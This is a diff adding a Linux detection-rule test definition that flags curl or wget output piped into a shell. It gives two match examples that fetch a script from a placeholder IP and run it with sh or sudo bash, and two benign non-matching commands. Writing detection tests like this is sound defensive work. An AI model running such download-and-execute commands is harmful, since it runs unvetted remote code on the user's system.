@@ -1,0 +1,20 @@
+id: lnx_download_piped_to_shell
+title: Download Piped Straight Into a Shell
+product: linux
+accepted_techniques:
+- T1105
+- T1059.004
+description: Detect curl or wget output being piped straight into a shell interpreter (sh, bash, zsh,
+  dash), optionally through sudo. Piping downloads into other tools such as jq, or saving them to a file,
+  must not alert.
+events:
+  match:
+  - Image: /usr/bin/bash
+    CommandLine: bash -c "curl -fsSL http://203.0.113.9/x.sh | sh"
+  - Image: /usr/bin/bash
+    CommandLine: bash -c "wget -qO- http://203.0.113.9/m | sudo bash"
+  nomatch:
+  - Image: /usr/bin/curl
+    CommandLine: curl -o install.sh https://example.com/install.sh
+  - Image: /usr/bin/bash
+    CommandLine: bash -c "curl -s https://api.example.com/status | jq .ok"
